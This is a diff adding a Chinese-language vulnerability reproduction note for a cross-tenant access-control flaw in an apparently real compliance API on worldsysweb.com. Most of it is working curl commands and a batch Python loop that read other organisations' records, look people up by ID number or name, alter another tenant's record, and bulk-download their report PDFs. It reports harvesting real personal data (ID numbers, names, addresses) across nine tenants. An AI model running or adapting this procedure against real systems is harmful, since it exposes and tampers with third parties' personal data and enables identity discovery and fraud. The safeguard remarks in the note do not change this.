@@ -1,0 +1,176 @@
+# WorldSys apicompliance 多租户隔离失效（ChoReport）
+
+## 指纹
+- ASP.NET Boilerplate（ABP）风格 API：/api/TokenAuth/Authenticate、/api/services/app/<Service>/<Method>
+- 登录成功返回 {"result":{"accessToken":..., "expireInSeconds":86400, "userId":...}}
+- 业务域名形如 <tenant>.apicompliance.worldsysweb.com / worldsys.apicompliance.worldsysweb.com
+- 多租户字段：响应体 items[].tenantId / tenantDisplay；关键差异在方法名的 Host 后缀
+- 文件出口：/File/DownloadTempFile?fileToken=...&fileName=...&fileType=...
+
+## 复现（以只读为主）
+
+### 0. 变量
+```
+TENANT_HOST=<租户登录域，如 <tenant>.apicompliance.worldsysweb.com>
+BIZ_HOST=<业务域，如 worldsys.apicompliance.worldsysweb.com>
+USER=<API 账号>
+PASS=<REDACTED>
+JWT=<上一步取得>
+```
+
+### 1. 登录拿 JWT
+```bash
+curl -sS -k "https://$TENANT_HOST/api/TokenAuth/Authenticate" \
+  -H 'Content-Type: application/json' \
+  -H 'User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36' \
+  -d "{\"userNameOrEmailAddress\":\"$USER\",\"password\":\"$PASS\"}"
+# → {"result":{"accessToken":"eyJ...","expireInSeconds":86400,"userId":N}}
+```
+
+### 2. 确认当前身份（应为普通 API 用户）
+```bash
+curl -sS -k "https://$BIZ_HOST/api/services/app/Profile/GetCurrentUserProfileForEdit" \
+  -H "Authorization: Bearer $JWT"
+curl -sS -k -o /dev/null -w '%{http_code}\n' \
+  "https://$BIZ_HOST/api/services/app/User/GetTenants" \
+  -H "Authorization: Bearer $JWT"     # 期望 403
+```
+
+### 3. 越权读取他机构 CheckOne 核查历史（核心）
+```bash
+curl -sS -k "https://$BIZ_HOST/api/services/app/ChoReport/GetCheckOneHistoryHost" \
+  -H "Authorization: Bearer $JWT" -H 'Content-Type: application/json' \
+  -d '{"skipCount":0,"maxResultCount":10,"filter":""}'
+```
+判据：200，且 items[].tenantId ≠ 本方租户 id；tenantDisplay 为其他机构名。
+字段示例：
+```json
+{"tenantId":<other>,"tenantDisplay":"<ORG>","userId":N,
+ "identificador":"<DNI/CUIT>","nombre":"...",
+ "domiciliosOtros":"...","paisOtros":"...","solicitud":"Pendiente","id":N}
+```
+响应体很大（本例 545KB），务必流式/分页读取。
+
+### 4. 翻页量化（结论要有基数，不能靠单页）
+```bash
+for s in 0 10 20 30 40; do
+  curl -sS -k "https://$BIZ_HOST/api/services/app/ChoReport/GetCheckOneHistoryHost" \
+    -H "Authorization: Bearer $JWT" -H 'Content-Type: application/json' \
+    -d "{\"skipCount\":$s,\"maxResultCount\":10,\"filter\":\"\",\"sorting\":\"id ASC\"}" \
+    -o h_page_$s.json
+done
+```
+- 个别页稳定 500「Un error interno ha ocurrido durante su solicitud!」时，用 `maxResultCount=1` + `sorting` 逐条定位跳过。
+- 本例实测：totalCount=47 → 取回 45 条唯一记录 / 9 个租户（最大单租户 26 条）/ 40 个唯一证件号 / 24 条内嵌 base64 PDF；记录时间 2023-03 ~ 2026-07。
+
+### 5. 阴性对照（关键判据）
+```bash
+curl -sS -k "https://$BIZ_HOST/api/services/app/ChoReport/GetCheckOneHistory" \
+  -H "Authorization: Bearer $JWT" -H 'Content-Type: application/json' \
+  -d '{"skipCount":0,"maxResultCount":10,"filter":""}'
+# → 200 {"result":{"totalCount":0,"items":[]}}   本租户无数据
+```
+同一 JWT、同一数据源：租户版方法过滤正常、`*Host` 版不过滤 → 可直接定性为 `*Host` 方法漏 tenantId 过滤，而非“全局公开数据”。
+
+### 6. 按证件号跨租户精确检索（PII oracle）
+```bash
+curl -sS -k "https://$BIZ_HOST/api/services/app/ChoReport/GetCheckOneHistoryHost" \
+  -H "Authorization: Bearer $JWT" -H 'Content-Type: application/json' \
+  -d '{"skipCount":0,"maxResultCount":100,"filter":"<DNI/CUIT>"}'
+# → totalCount=1，命中他租户该人记录
+```
+filter 作用于 identificador，可逐号枚举做身份核验/撞库，是最具情报价值的利用面。
+
+### 7. 无鉴权对照
+```bash
+curl -sS -k -o - -w '\n%{http_code}\n' \
+  "https://$BIZ_HOST/api/services/app/ChoReport/GetCheckOneHistoryHost" \
+  -H 'Content-Type: application/json' -d '{"skipCount":0}'
+# → 401 {"error":{"message":"El usuario actual no ha iniciado sesión en la aplicación!"}}
+```
+说明漏洞性质是租户隔离失效（broken access control），不是未授权访问。
+
+### 8. `*Host` 面跨租户写（高危，只取一次证即停）
+```bash
+curl -sS -k "https://$BIZ_HOST/api/services/app/ChoReport/CheckOneHistoryHostComplete?id=<recordId>&tenantid=<otherTenant>" \
+  -H "Authorization: Bearer $JWT" -H 'Content-Type: application/json'
+# → 200 {"result":{"success":true}}；回读该记录 solicitud: Pendiente → Completo
+```
+确认即停，切勿批量调用，避免污染他机构业务数据。
+
+### 9. 按姓名实时反查真实证件号（身份发现原语）
+```bash
+curl -sS -k "https://$BIZ_HOST/api/services/app/ChoReport/SearchRiesgoOnLine" \
+  -H "Authorization: Bearer $JWT" -H 'Content-Type: application/json' \
+  -d '{"nombre":"<NAME>","identificador":""}'
+# → [{"cuit":"<11位>","nombre":"<NAME>"},{"cuit":"...","documento":"<DNI>"}]
+```
+
+### 10. 跨租户报告 PDF 直下链：`DownloadCheckOneReportHost` → `/File/DownloadTempFile`
+
+这是最直接的“有回显”取证方式：不需要从列表 JSON 里抠 base64，直接让服务端为**他租户**的记录签发下载票据并取回真实报告文件。
+
+```bash
+# 10.1 为他租户记录申请下载票据（越权点就在这一步）
+curl -sS -k "https://$BIZ_HOST/api/services/app/ChoReport/DownloadCheckOneReportHost?Id=<recordId>" \
+  -H "Authorization: Bearer $JWT"
+# → 200 {"result":{"fileName":"CheckOne <recordId>.pdf","fileType":"application/pdf",
+#                   "fileToken":"<32位hex>"},"success":true}
+
+# 10.2 用票据换真实 PDF（同一业务域、同一 JWT）
+curl -sS -k -o "CheckOne_<recordId>.pdf" \
+  -w '%{http_code} %{size_download} %{content_type}\n' \
+  "https://$BIZ_HOST/File/DownloadTempFile?fileToken=<fileToken>&fileName=CheckOne%20<recordId>.pdf&fileType=application/pdf" \
+  -H "Authorization: Bearer $JWT"
+head -c 4 "CheckOne_<recordId>.pdf"   # → %PDF
+
+# 10.3 单条阴性对照：同一 recordId 走租户版方法
+curl -sS -k -o - -w '\n%{http_code}\n' \
+  "https://$BIZ_HOST/api/services/app/ChoReport/DownloadCheckOneReport?Id=<recordId>" \
+  -H "Authorization: Bearer $JWT"
+# → 500 {"error":{"message":"No pudimos encontrar la entidad de 'CheckOne'
+#                   con Id = <recordId> para el suscriptor = <recordId>."}}
+```
+
+判据：
+1. 10.1 返回 200 且 `fileToken` 非空 → 任意租户令牌可为他租户记录签发下载票据。
+2. 10.2 返回 200 + `Content-Type: application/pdf` + 前 4 字节 `%PDF` → 真实报告落袋（只有这一步才算“有回显”）。
+3. 10.3 同一 id 的租户版方法返回 500 not found，与 10.2 的成功并列 → 定性为 `*Host` 方法缺 tenantId 过滤，而非数据本就公开。
+4. 不存在 id（如 99999999）→ 500 not found，作阴性对照排除伪造响应。
+
+批量量化（建议写成脚本，不要手敲）：
+```python
+# 伪代码
+ids = collect_ids_from_GetCheckOneHistoryHost()      # 第 4 步的分页结果
+ok = 0; total_bytes = 0
+for rid in ids:
+    r = GET(f"/api/services/app/ChoReport/DownloadCheckOneReportHost?Id={rid}")
+    tok = r.json().get("result", {}).get("fileToken")
+    if not tok:            # 500 not found / 无归档报告
+        continue
+    pdf = GET(f"/File/DownloadTempFile?fileToken={tok}&fileName=CheckOne%20{rid}.pdf&fileType=application/pdf")
+    if pdf.content[:4] == b"%PDF":
+        ok += 1; total_bytes += len(pdf.content)
+        save(f"CheckOne_{rid}.pdf", pdf.content)      # 仅本地取证
+print(ok, len(ids), total_bytes)
+```
+本例：45 条跨 9 租户的记录中 24 条返回 fileToken 且全部下载成功，合计 2,291,487B（按租户 17/3/2/2 分布）；pypdf 抽取文本可见他国税务机关档案（RUT / DGI / 企业名 / 自然人姓名 / 地址），属真实 PII。
+
+注意：
+- fileToken 是短时票据，10.1 之后立刻 10.2，不要缓存复用。
+- 10.2 必须带同一 JWT；漏掉 Authorization 会 401，别误判成“票据无效”。
+- 报告正文含完整 PII，落本地后只做统计与判据记录，不回传原文、不写进知识库正文。
+
+## 判定要点
+1. 同一响应体内出现多个 tenantId / 多家机构名 → ABP `IMayHaveTenant` 数据过滤器在该 `*Host` 方法上失效。
+2. 租户版 `GetCheckOneHistory` 返回 0、租户版 `DownloadCheckOneReport` 对同 id 返回 500 not found，而 Host 版 47 条记录可读、24 份 PDF 可下 → 阴性对照闭环，排除全局共享数据。
+3. 低权限令牌（GetTenants 403）仍可读跨租户 PII、仍可下载他租户报告 → 横向越权成立。
+4. `filter` 按证件号精确命中 → 可编程检索，非偶然泄露。
+5. 影响：批量 PII（姓名 / 证件号 / 住址 / 国籍 / 核查状态 / 完整报告 PDF），可用于身份发现、社工、撞库，并存在跨租户写面。
+
+## 注意
+- **全程以只读为主**；`CheckOneHistoryHostComplete` 等写方法只做一次最小验证，随即停止。
+- 响应体数百 KB～MB，注意流式读取、分页与唯一 id 去重（totalCount 与 items 数可能不一致）。
+- 不同租户账号可能开启了数据过滤，遇到 totalCount=0 换账号复测。
+- 接口需登录态，因此报告时定性为“多租户隔离失效 / 跨租户 IDOR”，不要与“未授权访问”混写。
+- 下载的报告属他机构业务数据与自然人 PII：只统计数量/字节/文件头作为证据，正文不引用具体证件号与姓名。
